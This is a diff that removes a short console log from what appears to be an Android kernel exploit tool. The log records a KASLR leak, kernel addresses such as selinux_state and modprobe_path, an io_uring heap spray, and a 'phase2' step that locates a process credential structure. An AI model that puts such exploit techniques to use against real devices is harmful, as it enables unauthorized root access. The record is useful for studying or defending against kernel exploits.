@@ -1,8 +1,0 @@
-﻿[*] loaded target JSON /data/local/tmp/targets/q3_53145330044500520.json
-[*] macaron uid=2000 cpu_freq=19200000 target=q3_53145330044500520 build=53145330044500520 pool=512 scans=64 spray=8 delay=100000ns
-[*] kernel=5.10.252-ge3ce31dc3774 text_static=0xffffffc008000000 (target: /data/local/tmp/targets/q3_53145330044500520.json) cfi=1 io_uring=1 af_unix_stream=1 reclaim=io_uring_sqe kaslr_reg=x28
-[+] KASLR: x28=0xffffffe3110e1d38  _text=0xffffffe30f200000
-[*] _text=0xffffffe30f200000 selinux_state=0xffffffe311b531d8 modprobe_path=0xffffffe311918790 sk_data_ready_target=0xffffffe31063fb88
-[+] phase1 ok at attempt 155 (0.63s)
-[*] kmem sample cs=0xffffffe30f40b370 ptr=0xffffff888c69b9c0 req=168 alloc=192
-[+] phase2: cred=0xffffff888c69b9c0 cap_val=0xffffffe3119187cf
